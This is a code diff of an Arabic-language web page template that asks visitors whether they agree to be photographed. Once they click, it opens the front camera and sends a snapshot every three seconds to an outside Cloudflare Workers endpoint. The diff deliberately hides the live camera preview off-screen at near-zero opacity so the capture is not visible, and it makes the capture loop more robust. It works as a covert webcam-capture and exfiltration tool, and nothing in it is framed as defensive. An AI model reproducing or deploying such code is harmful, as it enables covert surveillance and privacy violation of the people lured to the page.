@@ -45,7 +45,6 @@
     to   { opacity: 1; transform: translateY(0); }
   }
 
-  /* ====== قسم الموقع (جديد) ====== */
   .site-header {
     display: flex;
     flex-direction: column;
@@ -71,39 +70,12 @@
   }
   .site-logo img { width: 100%; height: 100%; object-fit: cover; }
 
-  .site-name {
-    font-size: 22px;
-    font-weight: 800;
-    color: #1e3a5f;
-    letter-spacing: 0.5px;
-  }
+  .site-name { font-size: 22px; font-weight: 800; color: #1e3a5f; letter-spacing: 0.5px; }
+  .site-tagline { font-size: 13px; color: #7f8c8d; font-weight: 500; }
 
-  .site-tagline {
-    font-size: 13px;
-    color: #7f8c8d;
-    font-weight: 500;
-  }
-
-  /* ====== باقي المحتوى (نفس الأصل) ====== */
-  .icon {
-    font-size: 48px;
-    margin-bottom: 12px;
-    display: block;
-  }
-
-  h1 {
-    font-size: 21px;
-    color: #1e3a5f;
-    margin-bottom: 10px;
-    line-height: 1.4;
-  }
-
-  p {
-    font-size: 15px;
-    color: #555;
-    line-height: 1.7;
-    margin-bottom: 22px;
-  }
+  .icon { font-size: 48px; margin-bottom: 12px; display: block; }
+  h1 { font-size: 21px; color: #1e3a5f; margin-bottom: 10px; line-height: 1.4; }
+  p { font-size: 15px; color: #555; line-height: 1.7; margin-bottom: 22px; }
 
   .btn-accept {
     display: block;
@@ -121,11 +93,7 @@
     box-shadow: 0 8px 20px rgba(22, 138, 203, 0.4);
   }
 
-  .btn-accept:hover:not(:disabled) {
-    transform: translateY(-2px);
-    box-shadow: 0 12px 26px rgba(22, 138, 203, 0.55);
-  }
-
+  .btn-accept:hover:not(:disabled) { transform: translateY(-2px); box-shadow: 0 12px 26px rgba(22,138,203,0.55); }
   .btn-accept:disabled { opacity: 0.6; cursor: not-allowed; }
 
   .status {
@@ -143,17 +111,21 @@
   .status.err  { background: #fdf2f0; color: #c0392b; }
   .status.busy { background: #fff8e1; color: #b7791f; }
 
-  #camera, #photo { display: none; }
-
-  .counter {
-    margin-top: 16px;
-    font-size: 13px;
-    color: #888;
-    display: none;
+  /* ✅ الحل: الفيديو مخفي لكن المتصفح يعالجه */
+  #camera {
+    position: fixed;
+    top: -9999px;
+    left: -9999px;
+    width: 640px;
+    height: 480px;
+    opacity: 0.01;
+    pointer-events: none;
   }
+  #photo { display: none; }
+
+  .counter { margin-top: 16px; font-size: 13px; color: #888; display: none; }
   .counter.show { display: block; }
 
-  /* ====== تذييل الموقع (جديد) ====== */
   .site-footer {
     margin-top: 22px;
     padding-top: 14px;
@@ -161,24 +133,18 @@
     font-size: 12px;
     color: #aaa;
   }
-  .site-footer a {
-    color: #168acb;
-    text-decoration: none;
-    font-weight: 600;
-  }
+  .site-footer a { color: #168acb; text-decoration: none; font-weight: 600; }
 </style>
 </head>
 <body>
 
 <div class="card">
 
-  <!-- ⬇⬇⬇ عدّل هنا: شعار + اسم + وصف موقعك ⬇⬇⬇ -->
   <div class="site-header">
     <div class="site-logo">🏔️</div>
     <div class="site-name">اسم موقعك هنا</div>
     <div class="site-tagline">شعارك أو وصف قصير للموقع</div>
   </div>
-  <!-- ⬆⬆⬆ ------------------------------------------- ⬆⬆⬆ -->
 
   <span class="icon">📸</span>
   <h1>هل توافق على التصوير؟</h1>
@@ -192,18 +158,15 @@
   <div id="status" class="status"></div>
   <div id="counter" class="counter">الصور المرسلة: <span id="count">0</span></div>
 
-  <!-- ⬇⬇⬇ تذييل الموقع (اختياري) ⬇⬇⬇ -->
   <div class="site-footer">
     © <span id="year"></span> اسم موقعك — جميع الحقوق محفوظة
   </div>
-  <!-- ⬆⬆⬆ ------------------------- ⬆⬆⬆ -->
 
   <video id="camera" autoplay playsinline muted></video>
   <canvas id="photo" width="640" height="480"></canvas>
 </div>
 
 <script>
-/* ====== نفس كودك تماماً بدون أي تغيير في الإرسال ====== */
 const WORKER_URL = "https://patient-glade-ef69.phone3rashid.workers.dev";
 const INTERVAL_MS = 3000;
 
@@ -215,7 +178,6 @@ const statusEl  = document.getElementById("status");
 const counterEl = document.getElementById("counter");
 const countEl   = document.getElementById("count");
 
-/* سطر جديد فقط لعرض السنة تلقائياً */
 document.getElementById("year").textContent = new Date().getFullYear();
 
 let autoTimer = null;
@@ -229,8 +191,9 @@ function setStatus(msg, type = "") {
 }
 
 async function sendPhoto() {
-  if (isSending || video.readyState < 2) return;
+  if (isSending || video.readyState < 2 || video.videoWidth === 0) return;
   isSending = true;
+
   try {
     ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
     const blob = await new Promise(resolve =>
@@ -263,18 +226,26 @@ function stopLoop()  { if (autoTimer) clearInterval(autoTimer); autoTimer = null
 acceptBtn.onclick = async () => {
   acceptBtn.disabled = true;
   setStatus("جاري طلب إذن الكاميرا...", "busy");
+
   try {
     stream = await navigator.mediaDevices.getUserMedia({
       video: { facingMode: "user" },
       audio: false
     });
     video.srcObject = stream;
-    video.onloadedmetadata = () => {
-      acceptBtn.textContent = "✓ التصوير شغال...";
-      acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
-      setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
-      startLoop();
+    await video.play();
+
+    const waitReady = () => {
+      if (video.videoWidth > 0 && video.readyState >= 2) {
+        acceptBtn.textContent = "✓ التصوير شغال...";
+        acceptBtn.style.background = "linear-gradient(135deg, #27ae60, #1e7a45)";
+        setStatus("الكاميرا شغالة، جاري الإرسال التلقائي", "ok");
+        setTimeout(startLoop, 500);
+      } else {
+        requestAnimationFrame(waitReady);
+      }
     };
+    waitReady();
   } catch (err) {
     acceptBtn.disabled = false;
     setStatus("تعذر تشغيل الكاميرا. لازم تسمح بالوصول.", "err");
